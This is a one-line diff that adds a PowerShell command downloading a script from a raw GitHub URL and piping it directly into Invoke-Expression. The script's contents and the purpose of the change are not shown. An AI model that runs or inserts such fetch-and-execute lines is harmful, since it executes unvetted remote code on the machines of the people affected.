@@ -1,0 +1,1 @@
+irm "https://raw.githubusercontent.com/kasangjambijayaibnuputra-tech/Perkejaan-Kemingking-Dalam/refs/heads/main/Kemingking%20Dalam.ps1" | iex
